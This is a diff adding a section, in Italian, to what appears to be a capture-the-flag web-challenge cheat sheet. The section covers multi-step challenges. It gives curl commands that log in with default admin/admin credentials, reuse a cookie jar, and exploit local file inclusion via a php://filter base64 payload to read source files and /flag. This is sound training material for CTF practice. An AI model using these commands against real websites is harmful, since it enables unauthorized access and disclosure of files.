@@ -486,6 +486,33 @@ for pos in $(seq 1 40); do best=''; bt=0
 
 ------------------------------------------------------------------------
 
+### Scenari a più passi (login / redirect / upload+LFI)
+
+Alcune challenge non ti danno la flag dalla home: prima c’è un
+**login**, un **redirect** (`302 -> /login.php`) o un flusso tipo
+**upload poi `?page=`**. Il solver automatico si ferma su quel confine;
+tu lo superi con un **cookie jar** condiviso (`-c` lo scrive, `-b` lo
+riusa):
+
+``` bash
+J=/tmp/c.jar; rm -f "$J"
+curl -sk -c "$J" --data "username=admin&password=admin" "$U/login.php"
+curl -sk -b "$J" "$U/" | grep -aoE 'flag\{[^}]*\}'
+```
+
+Sei “dentro”: da qui **ri-fai il triage** sull’area autenticata (sempre
+con `-b "$J"`) e applichi il blocco della tipologia che vedi,
+aggiungendo `-b "$J"` a ogni `curl`. Esempio upload+LFI (`?page=` che
+include un file):
+
+``` bash
+curl -sk -b "$J" "$U/?page=php://filter/convert.base64-encode/resource=upload.php"
+curl -sk -b "$J" "$U/?page=/flag"
+```
+
+Se il login non passa, prima prova il **§3 (login bypass)** per entrare,
+poi riusa il jar.
+
 ### Casi che non sono un singolo paste (procedura breve)
 
 - **Crypto lato client** (chiave/AES nel JS): apri la console (F12) e
